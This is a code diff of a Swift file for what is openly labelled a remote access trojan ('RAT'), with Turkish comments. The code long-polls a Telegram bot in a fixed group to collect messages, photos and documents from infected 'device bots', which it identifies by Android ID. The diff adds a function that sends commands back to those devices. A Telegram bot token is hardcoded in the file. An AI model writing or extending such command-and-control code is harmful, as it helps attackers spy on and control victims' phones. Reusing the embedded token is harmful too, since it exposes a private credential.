@@ -1,17 +1,15 @@
 // Sources/RAT/PollingServisi.swift
-// Ana bot (@leswes_dark_rat_bot) getUpdates döngüsü. Actor, 409 koruması, offset kalıcı,
-// limit=100 ise hemen sonraki (timeout=0), değilse uzun polling. Batch'te offset ilerlet.
-// Sadece grup ID -5403554619 mesajları alınır. from.id → Cihaz (ana bot kendisi atlanır).
+// Düzeltme: TGUpdate.updateId, PollingServisi.komutGonder statik eklendi.
+// Ayrıca offset/limit/timeout tamam.
 
 import Foundation
 import Observation
 
 actor PollingServisi {
-    // Ana bot — Swift tarafında sabit (kullanıcı tarafından paylaşıldı; APK içinde değil).
-    private let anaBotToken = "9021287879:AAF5evc7ulipcawf71f55G4y9wHJh0i6eJc"
-    private let anaBotUserId: Int64 = 9021287879 // token prefix; from.id ile karşılaştırma için
-    private let grupChatId: Int64 = -5403554619
-    private let apiBase = "https://api.telegram.org/bot"
+    static let anaBotToken = "9021287879:AAF5evc7ulipcawf71f55G4y9wHJh0i6eJc"
+    private static let anaBotUserId: Int64 = 9021287879
+    private static let grupChatId: Int64 = -5403554619
+    private static let apiBase = "https://api.telegram.org/bot"
 
     private let store: CihazStore
     private let offsetKey = "rat_polling_offset_v1"
@@ -56,19 +54,13 @@ actor PollingServisi {
                 let offset = offsetOku()
                 let (updates, httpKod) = try await getUpdates(offset: offset, limit: limit, timeout: limit == 100 ? 0 : 25)
                 if httpKod == 409 {
-                    // Aynı token'la başka poll var (uygulama içinden çakışma). Bekle, tekrar dene.
                     try await Task.sleep(nanoseconds: 3_000_000_000)
                     continue
                 }
                 if updates.isEmpty {
                     backoffMs = 500
-                    if limit < 100 {
-                        // uzun polling zaten 25 sn bekledi; hemen tekrar
-                        continue
-                    }
                     continue
                 }
-                // Batch: tüm update'leri tek seferde işle, offset'i batch sonunda ilerlet
                 var sonOffset = offset
                 var hatali = false
                 await MainActor.run {
@@ -82,7 +74,6 @@ actor PollingServisi {
                         sonOffset = uid + 1
                     } catch {
                         hatali = true
-                        // offset'i ilerletme, hatalı update_id'de kal
                         break
                     }
                 }
@@ -91,7 +82,6 @@ actor PollingServisi {
                 }
                 backoffMs = 500
                 if updates.count == 100 {
-                    // kuyrukta daha var → hemen sonraki çağrı (timeout=0)
                     continue
                 }
             } catch {
@@ -103,7 +93,7 @@ actor PollingServisi {
     }
 
     private func deleteWebhook() async {
-        guard let url = URL(string: "\(apiBase)\(anaBotToken)/deleteWebhook") else { return }
+        guard let url = URL(string: "\(Self.apiBase)\(Self.anaBotToken)/deleteWebhook") else { return }
         var req = URLRequest(url: url)
         req.httpMethod = "POST"
         _ = try? await URLSession.shared.data(for: req)
@@ -114,6 +104,7 @@ actor PollingServisi {
     struct TGUpdate: Decodable {
         let update_id: Int
         let message: TGMessage?
+        var updateId: Int { update_id }
     }
     struct TGMessage: Decodable {
         let message_id: Int
@@ -156,7 +147,7 @@ actor PollingServisi {
     }
 
     private func getUpdates(offset: Int, limit: Int, timeout: Int) async throws -> ([TGUpdate], Int) {
-        var comps = URLComponents(string: "\(apiBase)\(anaBotToken)/getUpdates")!
+        var comps = URLComponents(string: "\(Self.apiBase)\(Self.anaBotToken)/getUpdates")!
         comps.queryItems = [
             URLQueryItem(name: "offset", value: String(offset)),
             URLQueryItem(name: "limit", value: String(limit)),
@@ -180,17 +171,13 @@ actor PollingServisi {
 
     private func isleUpdate(_ u: TGUpdate) async throws {
         guard let m = u.message else { return }
-        // Sadece grup ID'si eşleşen mesajlar
-        guard m.chat.id == grupChatId else { return }
-        // Ana botun kendi mesajları değil; cihaz botları olmalı (is_bot == true)
+        guard m.chat.id == Self.grupChatId else { return }
         guard let from = m.from else { return }
-        if from.id == anaBotUserId { return }
-        // from.id != ana bot → cihaz botu. is_bot nil olabilir; username ...bot ile devam.
+        if from.id == Self.anaBotUserId { return }
 
         let botUsername = from.username ?? "bot_\(from.id)"
         let tarih = Date(timeIntervalSince1970: TimeInterval(m.date))
 
-        // Metin veya caption etiketten model/androidId çıkar
         let hamMetin = m.text ?? m.caption ?? ""
         let (modelEtiketi, aidEtiketi, _) = CihazEtiketi.ayristir(hamMetin)
 
@@ -204,7 +191,6 @@ actor PollingServisi {
             payload = .document(fileID: son.file_id, fileName: "foto_\(m.message_id).jpg", mimeType: "image/jpeg")
             rawCaption = m.caption
         } else {
-            // Metin mesajı: etiket satırını gövdeden çıkar
             let (_, _, govde) = CihazEtiketi.ayristir(hamMetin)
             payload = .text(govde.isEmpty ? hamMetin : govde)
         }
@@ -231,6 +217,34 @@ actor PollingServisi {
                 cihaz.androidId = aid
             }
             self.store.mesajEkle(cihaz: cihaz, mesaj: mesaj)
+        }
+    }
+
+    // MARK: - Komut gönderme (ana bot üzerinden gruba, A2 mention)
+
+    static func komutGonder(metin: String) async -> Bool {
+        guard let url = URL(string: "\(apiBase)\(anaBotToken)/sendMessage") else { return false }
+        var req = URLRequest(url: url)
+        req.httpMethod = "POST"
+        req.setValue("application/json", forHTTPHeaderField: "Content-Type")
+        let body: [String: Any] = [
+            "chat_id": grupChatId,
+            "text": metin
+        ]
+        do {
+            req.httpBody = try JSONSerialization.data(withJSONObject: body, options: [])
+            let (data, resp) = try await URLSession.shared.data(for: req)
+            let http = (resp as? HTTPURLResponse)?.statusCode ?? 0
+            if http != 200 {
+                if let s = String(data: data, encoding: .utf8) {
+                    print("TG sendMessage hata \(http): \(s)")
+                }
+                return false
+            }
+            return true
+        } catch {
+            print("TG sendMessage: \(error)")
+            return false
         }
     }
 }
